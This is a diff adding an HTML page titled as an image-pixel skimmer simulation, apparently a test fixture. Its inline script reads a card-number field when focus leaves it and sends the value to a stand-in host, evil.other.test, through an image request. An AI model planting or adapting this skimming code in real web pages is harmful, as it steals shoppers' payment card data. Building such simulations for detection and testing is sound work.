@@ -1,0 +1,21 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Image pixel skimmer simulation</title>
+  </head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" />
+    <button type="button">Continue</button>
+    <script>
+      const field = document.querySelector("#card");
+      field.addEventListener("blur", () => {
+        const pixel = new Image();
+        pixel.src = `http://evil.other.test/pixel?data=${encodeURIComponent(field.value)}`;
+        document.body.append(pixel);
+      });
+    </script>
+  </body>
+</html>
